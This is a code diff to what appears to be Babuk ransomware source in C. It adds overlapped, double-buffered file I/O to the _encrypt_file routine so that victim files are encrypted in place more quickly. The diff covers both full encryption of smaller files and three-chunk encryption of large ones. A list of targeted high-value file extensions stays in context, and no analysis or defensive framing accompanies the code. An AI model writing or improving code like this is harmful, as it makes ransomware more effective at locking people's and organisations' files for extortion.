@@ -118,6 +118,7 @@ static HCRYPTPROV hProv = 0;
 #define CONST_LARGE_FILE 0x1400000
 #define CONST_MEDIUM_FILE 0x500000
 #define CONST_CHUNK 0x400000
+#define CONST_IO 0x100000
 #define CONST_BLOCKS 3
 
 static const WCHAR* high_value[] = { L".doc", L".docx", L".xls", L".xlsx", L".ppt", L".pptx", L".pdf", L".odt", L".rtf", L".txt", L".csv", L".sql", L".mdb", L".accdb", L".pst", L".ost", L".eml", L".msg", L".kdbx", L".key", L".pfx", L".psd", L".ai", L".indd", L".dwg", L".dxf", L".jpg", L".jpeg", L".png", L".tif", L".raw", L".cr2", L".nef", L".mp4", L".mov", L".zip", L".rar", L".7z", L".bak", L".vhdx", L".vmdk", L".qcow2", L".iso" };
@@ -151,6 +152,42 @@ struct BABUK_FILEMETA {
     LONGLONG                   flag4;
 };
 
+static BOOL _ov_sub(HANDLE h, BOOL wr, void* buf, DWORD n, LONGLONG off, OVERLAPPED* ov) {
+    DWORD d = 0;
+    ov->Offset = (DWORD)(off & 0xFFFFFFFF);
+    ov->OffsetHigh = (DWORD)(off >> 32);
+    ResetEvent(ov->hEvent);
+    BOOL ok = wr ? WriteFile(h, buf, n, &d, ov) : ReadFile(h, buf, n, &d, ov);
+    if (!ok && GetLastError() != ERROR_IO_PENDING) return FALSE;
+    return TRUE;
+}
+static BOOL _ov_done(HANDLE h, DWORD n, OVERLAPPED* ov) {
+    if (WaitForSingleObject(ov->hEvent, INFINITE) != 0) return FALSE;
+    DWORD d = 0;
+    if (!GetOverlappedResult(h, ov, &d, FALSE)) return FALSE;
+    return d == n;
+}
+static BOOL _enc_range(HANDLE h, ECRYPT_ctx* c, BYTE* b0, BYTE* b1, OVERLAPPED* o0, OVERLAPPED* o1, LONGLONG start, LONGLONG len) {
+    if (len <= 0) return TRUE;
+    BYTE* bufs[2]; bufs[0] = b0; bufs[1] = b1;
+    OVERLAPPED* ovs[2]; ovs[0] = o0; ovs[1] = o1;
+    LONGLONG off = start, left = len;
+    int cur = 0;
+    DWORD curLen = (DWORD)(left > CONST_IO ? CONST_IO : left);
+    if (!_ov_sub(h, FALSE, bufs[0], curLen, off, ovs[0])) return FALSE;
+    for (;;) {
+        if (!_ov_done(h, curLen, ovs[cur])) return FALSE;
+        BYTE* b = bufs[cur];
+        ECRYPT_process_bytes(0, c, b, b, curLen);
+        if (!_ov_sub(h, TRUE, b, curLen, off, ovs[cur])) return FALSE;
+        off += curLen; left -= curLen;
+        if (left <= 0) { if (!_ov_done(h, curLen, ovs[cur])) return FALSE; return TRUE; }
+        DWORD nl = (DWORD)(left > CONST_IO ? CONST_IO : left);
+        if (!_ov_sub(h, FALSE, bufs[cur ^ 1], nl, off, ovs[cur ^ 1])) return FALSE;
+        if (!_ov_done(h, curLen, ovs[cur])) return FALSE;
+        cur ^= 1; curLen = nl;
+    }
+}
 void _encrypt_file(WCHAR* filePath) {
     const uint8_t basepoint[32] = { 9 };
 
@@ -176,7 +213,7 @@ void _encrypt_file(WCHAR* filePath) {
 
         if (MoveFileExW(filePath, newName, MOVEFILE_WRITE_THROUGH | MOVEFILE_REPLACE_EXISTING) != 0) {
         retry:;
-            HANDLE hFile = CreateFileW(newName, GENERIC_READ | GENERIC_WRITE, 0, 0, OPEN_EXISTING, FILE_FLAG_SEQUENTIAL_SCAN, 0);
+            HANDLE hFile = CreateFileW(newName, GENERIC_READ | GENERIC_WRITE, 0, 0, OPEN_EXISTING, FILE_FLAG_SEQUENTIAL_SCAN | FILE_FLAG_OVERLAPPED, 0);
             /* newName stays allocated for the retry path */
 
             DWORD dwRead;
@@ -200,19 +237,14 @@ void _encrypt_file(WCHAR* filePath) {
                     _memset((BYTE*)&babuk_keys, 0, sizeof(BABUK_KEYS));
                     _memset((BYTE*)&babuk_session, 0, sizeof(BABUK_SESSION));
 
-                    fileOffset.QuadPart = 0;
-                    SetFilePointerEx(hFile, fileOffset, 0, FILE_BEGIN);
-                    if (fileSize.QuadPart <= (LONGLONG)CONST_CHUNK * CONST_BLOCKS) {
-                        LONGLONG left = fileSize.QuadPart;
-                        while (left > 0) {
-                            DWORD want = (DWORD)(left > CONST_CHUNK ? CONST_CHUNK : left);
-                            if (!ReadFile(hFile, ioBuffer, want, &dwRead, 0) || dwRead != want) { writeOk = FALSE; break; }
-                            ECRYPT_process_bytes(0, &ctx, ioBuffer, ioBuffer, dwRead);
-                            SetFilePointerEx(hFile, fileOffset, 0, FILE_BEGIN);
-                            if (!WriteFile(hFile, ioBuffer, dwRead, &dwWrite, 0) || dwWrite != dwRead) { writeOk = FALSE; break; }
-                            fileOffset.QuadPart += dwRead;
-                            left -= dwRead;
-                        }
+                    BYTE* b1 = (BYTE*)_halloc(CONST_IO);
+                    OVERLAPPED o0; OVERLAPPED o1;
+                    ZeroMemory(&o0, sizeof(o0)); ZeroMemory(&o1, sizeof(o1));
+                    o0.hEvent = CreateEventW(0, TRUE, 0, 0);
+                    o1.hEvent = CreateEventW(0, TRUE, 0, 0);
+                    if (!b1 || !o0.hEvent || !o1.hEvent) writeOk = FALSE;
+                    else if (fileSize.QuadPart <= (LONGLONG)CONST_CHUNK * CONST_BLOCKS) {
+                        writeOk = _enc_range(hFile, &ctx, ioBuffer, b1, &o0, &o1, 0, fileSize.QuadPart);
                     }
                     else {
                         LONGLONG blockOff[CONST_BLOCKS];
@@ -220,20 +252,22 @@ void _encrypt_file(WCHAR* filePath) {
                         blockOff[1] = (fileSize.QuadPart / 2) - (CONST_CHUNK / 2);
                         blockOff[2] = fileSize.QuadPart - CONST_CHUNK;
                         for (int b = 0; b < CONST_BLOCKS; b++) {
-                            fileOffset.QuadPart = blockOff[b];
-                            SetFilePointerEx(hFile, fileOffset, 0, FILE_BEGIN);
-                            if (!ReadFile(hFile, ioBuffer, CONST_CHUNK, &dwRead, 0) || dwRead != CONST_CHUNK) { writeOk = FALSE; break; }
-                            ECRYPT_process_bytes(0, &ctx, ioBuffer, ioBuffer, dwRead);
-                            SetFilePointerEx(hFile, fileOffset, 0, FILE_BEGIN);
-                            if (!WriteFile(hFile, ioBuffer, dwRead, &dwWrite, 0) || dwWrite != dwRead) { writeOk = FALSE; break; }
+                            LONGLONG rl = fileSize.QuadPart - blockOff[b];
+                            if (rl > CONST_CHUNK) rl = CONST_CHUNK;
+                            if (!_enc_range(hFile, &ctx, ioBuffer, b1, &o0, &o1, blockOff[b], rl)) { writeOk = FALSE; break; }
                         }
                     }
 
                     _memset((BYTE*)&ctx, 0, sizeof(ECRYPT_ctx));
 
-                    fileOffset.QuadPart = 0;
-                    SetFilePointerEx(hFile, fileOffset, 0, FILE_END);
-                    if (writeOk) WriteFile(hFile, (BYTE*)&babuk_meta, sizeof(BABUK_FILEMETA), &dwWrite, 0);
+                    if (writeOk) {
+                        OVERLAPPED mo; ZeroMemory(&mo, sizeof(mo)); mo.hEvent = o0.hEvent;
+                        if (!_ov_sub(hFile, TRUE, (BYTE*)&babuk_meta, sizeof(BABUK_FILEMETA), fileSize.QuadPart, &mo)) writeOk = FALSE;
+                        else if (!_ov_done(hFile, sizeof(BABUK_FILEMETA), &mo)) writeOk = FALSE;
+                    }
+                    if (b1) _hfree(b1);
+                    if (o0.hEvent) CloseHandle(o0.hEvent);
+                    if (o1.hEvent) CloseHandle(o1.hEvent);
 
                     _hfree(ioBuffer);
                 }
